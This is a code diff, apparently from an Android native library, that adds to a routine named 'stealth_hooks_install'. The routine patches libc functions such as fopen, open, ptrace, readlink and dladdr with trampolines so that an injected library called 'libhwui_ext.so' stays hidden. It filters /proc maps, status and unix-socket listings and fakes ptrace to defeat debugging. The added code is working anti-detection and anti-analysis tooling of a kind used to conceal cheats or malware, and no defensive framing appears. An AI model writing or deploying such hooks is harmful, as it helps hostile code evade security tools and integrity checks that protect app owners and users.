@@ -10,10 +10,12 @@
 #include <sys/types.h>
 #include <sys/mman.h>
 #include <sys/syscall.h>
+#include <sys/ptrace.h>
 #include <link.h>
 #include <dirent.h>
 #include <cerrno>
 #include "safe_mem.h"
+
 static bool is_hidden(const char* s) {
     if (!s) return false;
     if (strstr(s, "libhwui_ext.so")) return true;
@@ -37,6 +39,16 @@ static bool is_status_path(const char* p) {
 static bool is_map_files_dir(const char* p) {
     if (!p) return false;
     return strstr(p, "/map_files") != nullptr;
+}
+static bool is_map_files_path(const char* p) {
+    if (!p) return false;
+    if (strncmp(p, "/proc/", 6) != 0) return false;
+    return strstr(p, "/map_files/") != nullptr;
+}
+static bool is_net_unix_path(const char* p) {
+    if (!p) return false;
+    if (strncmp(p, "/proc/", 6) != 0) return false;
+    return strstr(p, "/net/unix") != nullptr;
 }
 static void* build_trampoline(void* target) {
     void* mem = mmap(nullptr, 0x1000, PROT_READ | PROT_WRITE,
@@ -78,6 +90,7 @@ static bool install_branch(void* target, void* hook) {
     mprotect((void*) t_page, 0x2000, PROT_READ | PROT_EXEC);
     return true;
 }
+
 static FILE* (*g_call_fopen)(const char*, const char*) = nullptr;
 static FILE* (*g_call_fopen64)(const char*, const char*) = nullptr;
 static int   (*g_call_open)(const char*, int, ...) = nullptr;
@@ -85,6 +98,12 @@ static int   (*g_call_open64)(const char*, int, ...) = nullptr;
 static int   (*g_call_openat)(int, const char*, int, ...) = nullptr;
 static DIR*  (*g_call_opendir)(const char*) = nullptr;
 static int   (*g_call_dl)(int (*)(struct dl_phdr_info*, size_t, void*), void*) = nullptr;
+static long  (*g_call_ptrace)(int, pid_t, void*, void*) = nullptr;
+static ssize_t (*g_call_readlink)(const char*, char*, size_t) = nullptr;
+static ssize_t (*g_call_readlinkat)(int, const char*, char*, size_t) = nullptr;
+static int   (*g_call_dladdr)(const void*, Dl_info*) = nullptr;
+static uintptr_t g_self_base = 0, g_self_end = 0;
+
 static FILE* filtered_maps_file() {
     int src = (int) syscall(__NR_openat, -100, "/proc/self/maps", 0, 0);
     if (src < 0) return nullptr;
@@ -153,21 +172,93 @@ static int filtered_status_fd() {
     lseek(dst, 0, SEEK_SET);
     return dst;
 }
+static bool line_has_our_socket(const char* line) {
+    size_t ln = strlen(line);
+    for (size_t i = 0; i + 12 <= ln; i++) {
+        if (line[i] == '@' && line[i+1] == 's') {
+            bool hex_ok = true;
+            for (int k = 0; k < 8; k++) {
+                char c = line[i + 2 + k];
+                if (!((c >= '0' && c <= '9') || (c >= 'a' && c <= 'f'))) { hex_ok = false; break; }
+            }
+            if (hex_ok && line[i+10] == '_' && (line[i+11] == 'c' || line[i+11] == 's'))
+                return true;
+        }
+    }
+    return false;
+}
+static FILE* filtered_net_unix_file() {
+    int src = (int) syscall(__NR_openat, -100, "/proc/self/net/unix", 0, 0);
+    if (src < 0) return nullptr;
+    int dst = (int) syscall(__NR_memfd_create, "m", 0);
+    if (dst < 0) { close(src); return nullptr; }
+    FILE* sf = fdopen(src, "r");
+    if (!sf) { close(src); close(dst); return nullptr; }
+    char line[512];
+    while (fgets(line, sizeof(line), sf)) {
+        if (!line_has_our_socket(line)) write(dst, line, strlen(line));
+    }
+    fclose(sf);
+    lseek(dst, 0, SEEK_SET);
+    return fdopen(dst, "r");
+}
+static int filtered_net_unix_fd() {
+    int src = (int) syscall(__NR_openat, -100, "/proc/self/net/unix", 0, 0);
+    if (src < 0) return -1;
+    int dst = (int) syscall(__NR_memfd_create, "m", 0);
+    if (dst < 0) { close(src); return -1; }
+    FILE* sf = fdopen(src, "r");
+    if (!sf) { close(src); close(dst); return -1; }
+    char line[512];
+    while (fgets(line, sizeof(line), sf)) {
+        if (!line_has_our_socket(line)) write(dst, line, strlen(line));
+    }
+    fclose(sf);
+    lseek(dst, 0, SEEK_SET);
+    return dst;
+}
+static void compute_self_range() {
+    if (g_self_base) return;
+    void* p = dlsym(RTLD_DEFAULT, "dl_iterate_phdr");
+    if (!p) return;
+    auto raw = (int(*)(int(*)(struct dl_phdr_info*, size_t, void*), void*)) p;
+    struct Ctx { uintptr_t base, end; } c{0, 0};
+    raw([](struct dl_phdr_info* info, size_t, void* d) -> int {
+        auto* x = (Ctx*) d;
+        if (!info->dlpi_name || !strstr(info->dlpi_name, "libhwui_ext.so")) return 0;
+        uintptr_t lo = (uintptr_t)-1, hi = 0;
+        for (int i = 0; i < info->dlpi_phnum; i++) {
+            const auto& ph = info->dlpi_phdr[i];
+            if (ph.p_type != PT_LOAD) continue;
+            uintptr_t s = (uintptr_t) info->dlpi_addr + ph.p_vaddr;
+            uintptr_t e = s + ph.p_memsz;
+            if (s < lo) lo = s;
+            if (e > hi) hi = e;
+        }
+        x->base = lo; x->end = hi;
+        return 1;
+    }, &c);
+    g_self_base = c.base;
+    g_self_end = c.end;
+}
 static FILE* hook_fopen(const char* p, const char* m) {
     if (is_maps_path(p))   { FILE* f = filtered_maps_file(); if (f) return f; }
     if (is_status_path(p)) { FILE* f = filtered_status_file(); if (f) return f; }
+    if (is_net_unix_path(p)) { FILE* f = filtered_net_unix_file(); if (f) return f; }
     if (!g_call_fopen) return nullptr;
     return g_call_fopen(p, m);
 }
 static FILE* hook_fopen64(const char* p, const char* m) {
     if (is_maps_path(p))   { FILE* f = filtered_maps_file(); if (f) return f; }
     if (is_status_path(p)) { FILE* f = filtered_status_file(); if (f) return f; }
+    if (is_net_unix_path(p)) { FILE* f = filtered_net_unix_file(); if (f) return f; }
     if (!g_call_fopen64) return nullptr;
     return g_call_fopen64(p, m);
 }
 static int hook_open(const char* p, int flags, ...) {
     if (is_maps_path(p))   { int fd = filtered_maps_fd(); if (fd >= 0) return fd; }
     if (is_status_path(p)) { int fd = filtered_status_fd(); if (fd >= 0) return fd; }
+    if (is_net_unix_path(p)) { int fd = filtered_net_unix_fd(); if (fd >= 0) return fd; }
     int mode = 0;
     if (flags & (O_CREAT | O_TMPFILE)) {
         va_list ap; va_start(ap, flags); mode = va_arg(ap, int); va_end(ap);
@@ -178,6 +269,7 @@ static int hook_open(const char* p, int flags, ...) {
 static int hook_open64(const char* p, int flags, ...) {
     if (is_maps_path(p))   { int fd = filtered_maps_fd(); if (fd >= 0) return fd; }
     if (is_status_path(p)) { int fd = filtered_status_fd(); if (fd >= 0) return fd; }
+    if (is_net_unix_path(p)) { int fd = filtered_net_unix_fd(); if (fd >= 0) return fd; }
     int mode = 0;
     if (flags & (O_CREAT | O_TMPFILE)) {
         va_list ap; va_start(ap, flags); mode = va_arg(ap, int); va_end(ap);
@@ -188,6 +280,7 @@ static int hook_open64(const char* p, int flags, ...) {
 static int hook_openat(int dirfd, const char* p, int flags, ...) {
     if (is_maps_path(p))   { int fd = filtered_maps_fd(); if (fd >= 0) return fd; }
     if (is_status_path(p)) { int fd = filtered_status_fd(); if (fd >= 0) return fd; }
+    if (is_net_unix_path(p)) { int fd = filtered_net_unix_fd(); if (fd >= 0) return fd; }
     int mode = 0;
     if (flags & (O_CREAT | O_TMPFILE)) {
         va_list ap; va_start(ap, flags); mode = va_arg(ap, int); va_end(ap);
@@ -214,7 +307,30 @@ static int hook_dl(int (*cb)(struct dl_phdr_info*, size_t, void*), void* data) {
     DlCtx c{ cb, data };
     return g_call_dl(dl_wrap, &c);
 }
+static long hook_ptrace(int request, pid_t pid, void* addr, void* data) {
+    if (request == PTRACE_TRACEME) return 0;
+    if ((request == PTRACE_ATTACH || request == PTRACE_SEIZE) && pid == getpid()) return 0;
+    if (!g_call_ptrace) return -1;
+    return g_call_ptrace(request, pid, addr, data);
+}
+static ssize_t hook_readlink(const char* p, char* buf, size_t sz) {
+    if (is_map_files_path(p) || is_hidden(p)) { errno = ENOENT; return -1; }
+    if (!g_call_readlink) { errno = ENOSYS; return -1; }
+    return g_call_readlink(p, buf, sz);
+}
+static ssize_t hook_readlinkat(int dfd, const char* p, char* buf, size_t sz) {
+    if (is_map_files_path(p) || is_hidden(p)) { errno = ENOENT; return -1; }
+    if (!g_call_readlinkat) { errno = ENOSYS; return -1; }
+    return g_call_readlinkat(dfd, p, buf, sz);
+}
+static int hook_dladdr(const void* addr, Dl_info* info) {
+    uintptr_t a = (uintptr_t) addr;
+    if (g_self_base && a >= g_self_base && a < g_self_end) return 0;
+    if (!g_call_dladdr) return 0;
+    return g_call_dladdr(addr, info);
+}
 extern "C" void stealth_hooks_install() {
+    compute_self_range();
     void* p;
     void* p64;
     p = dlsym(RTLD_DEFAULT, "fopen");
@@ -256,5 +372,25 @@ extern "C" void stealth_hooks_install() {
         g_call_dl = (int(*)(int(*)(struct dl_phdr_info*, size_t, void*), void*))
                     build_trampoline(p);
         if (g_call_dl) install_branch(p, (void*) hook_dl);
+    }
+    p = dlsym(RTLD_DEFAULT, "ptrace");
+    if (p) {
+        g_call_ptrace = (long(*)(int, pid_t, void*, void*)) build_trampoline(p);
+        if (g_call_ptrace) install_branch(p, (void*) hook_ptrace);
+    }
+    p = dlsym(RTLD_DEFAULT, "readlink");
+    if (p) {
+        g_call_readlink = (ssize_t(*)(const char*, char*, size_t)) build_trampoline(p);
+        if (g_call_readlink) install_branch(p, (void*) hook_readlink);
+    }
+    p = dlsym(RTLD_DEFAULT, "readlinkat");
+    if (p) {
+        g_call_readlinkat = (ssize_t(*)(int, const char*, char*, size_t)) build_trampoline(p);
+        if (g_call_readlinkat) install_branch(p, (void*) hook_readlinkat);
+    }
+    p = dlsym(RTLD_DEFAULT, "dladdr");
+    if (p) {
+        g_call_dladdr = (int(*)(const void*, Dl_info*)) build_trampoline(p);
+        if (g_call_dladdr) install_branch(p, (void*) hook_dladdr);
     }
 }
